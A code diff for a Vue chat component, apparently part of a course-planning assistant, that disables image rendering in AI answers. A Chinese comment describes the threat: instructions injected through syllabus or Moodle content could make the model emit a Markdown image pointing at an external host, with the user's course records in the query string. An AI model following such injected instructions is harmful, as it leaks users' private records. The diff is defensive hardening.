@@ -31,7 +31,7 @@
           v-else-if="output.length === 0"
           class="loading loading-dots loading-md"
         ></span>
-        <VueMarkdown v-else :source="output" class="overflow-auto" />
+        <VueMarkdown v-else :source="output" :plugins="markdownPlugins" class="overflow-auto" />
         <CourseCandidates v-if="candidates.length" :courses="candidates" />
         <SchedulePlans v-if="plans.length" :plans="plans" />
         <!--
@@ -63,6 +63,7 @@ import { computed, onUnmounted, ref, watch } from "vue";
 import { Icon } from "@iconify/vue";
 import { useEventSource } from "@vueuse/core";
 import VueMarkdown from "vue-markdown-render";
+import type MarkdownIt from "markdown-it";
 import CourseCandidates from "./CourseCandidates.vue";
 import SchedulePlans from "./SchedulePlans.vue";
 
@@ -74,6 +75,12 @@ const emits = defineEmits<{
   (e: "finish", message: ChatMessage): void;
   (e: "error"): void;
 }>();
+
+// 回答裡的 Markdown 圖片一律不渲染。圖片會被瀏覽器自動載入,網址可以夾帶資料:
+// 模型若被課綱或 Moodle 內容裡的指令誘導,寫出 ![](https://外部網址/?d=修課紀錄),
+// 使用者什麼都不用點,資料就送出去了。回答本來就用不到圖片,關掉沒有代價。
+// nginx 的 CSP(img-src 'self')是第二道防線。
+const markdownPlugins = [(md: MarkdownIt) => md.disable("image")];
 
 const output = ref("");
 const canStop = ref(false);
